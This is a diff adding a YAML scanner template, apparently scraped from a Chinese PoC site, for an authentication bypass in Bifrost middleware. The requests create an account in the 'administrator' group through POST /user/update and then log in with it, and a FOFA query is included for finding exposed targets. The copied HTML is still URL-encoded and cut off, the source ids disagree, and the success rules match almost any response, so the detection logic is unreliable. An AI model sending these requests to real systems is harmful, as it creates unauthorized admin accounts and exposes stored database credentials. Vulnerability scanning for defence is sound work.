@@ -1,0 +1,135 @@
+Id:
+VulnIde: 'vuln-Tss-6888'
+Name: 'B6-1Bifrost-PermisssionAC'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/user/update'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/json
+    PostData: |-
+      {"UserName":"user","Password":"password","Group":"administrator","Host":""}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/dologin'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      Content-Type: application/json
+      X-Requested-With: XMLHttpRequest
+    PostData: |-
+      {"UserName":"test","Password":"123456"}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      login success
+      登录成功
+      admin admin
+      HTTP/1.1 200
+      token
+      session
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】B6-1Bifrost-PermisssionAC
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EB6-1Bifrost-PermisssionAC%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3EBifrost 中间件 X-Requested-With 存在身份认证绕过漏洞，未经身份认证的攻击者可未授权创建管理员权限账号，可通过删除请求头实现身份认证绕过，获取环境内配置各种数据库账户密码。%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970551823175.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3EFOFA：body="/dologin" && body="Bifrost"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /user/update HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+  Content-Type: application/json
+  Accept-Encoding: gzip
+  {"UserName":"user","Password":"password","Group":"administrator","Host":""}
+  %3C/pre%3E
+  %3Cp%3E效果图:%3Cbr%3E
+  %3Cimg src="/ueditor/php/upload/image/20240910/1725970552620477.png" alt="image"%3E%3Cbr%3E
+  使用创建的账号密码登录%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /dologin HTTP/1.1
+  Host: your-ip
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
+  Accept: application/json, text/javascript, */*; q=0.01
+  Accept-Language: zh-C
+  
+  【判定依据】响应出现登录/授权成功特征即判定。
+  【语料来源】xsssql（xsssql/aid-16763）
+Solution: |-
+  删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=116763
+  https://github.com/brokercap/Bifrost/security/advisories/GHSA-mxrx-fg8p-5p5j%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970551823175.png
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725970552620477.png
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: B6-1Bifrost-PermisssionAC
+    Description: |
+      【语料描述】B6-1Bifrost-PermisssionAC
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EB6-1Bifrost-PermisssionAC%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3EBifrost 中间件 X-Requested-With 存在身份认证绕过漏洞，未经身份认证的攻击者可未授权创建管理员权限账号，可通过删除请求头实现身份认证绕过，获取环境内配置各种数据库账户密码。%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725970551823175.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3EFOFA：body="/dologin" && body="Bifrost"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /user/update HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_14_3) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/12.0.3 Safari/605.1.15
+      Content-Type: application/json
+      Accept-Encoding: gzip
+      {"UserName":"user","Password":"password","Group":"administrator","Host":""}
+      %3C/pre%3E
+      %3Cp%3E效果图:%3Cbr%3E
+      %3Cimg src="/ueditor/php/upload/image/20240910/1725970552620477.png" alt="image"%3E%3Cbr%3E
+      使用创建的账号密码登录%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /dologin HTTP/1.1
+      Host: your-ip
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0
+      Accept: application/json, text/javascript, */*; q=0.01
+      Accept-Language: zh-C
+      
+      【判定依据】响应出现登录/授权成功特征即判定。
+      【语料来源】xsssql（xsssql/aid-16763）
+    Solution: |
+      删除/禁用默认与弱口令账户，强制强密码策略；未登录接口做会话校验与权限最小化。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Authentication Bypass / Unauthorized Access (xsssql aid-16763)
+    Description: |
+      [Corpus] Authentication Bypass / Unauthorized Access in the component described by the article (aid-16763). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Remove or disable default and weak credentials, enforce strong password policy; require session validation and least privilege on unauthenticated endpoints.
+    AffectedProducts: ""
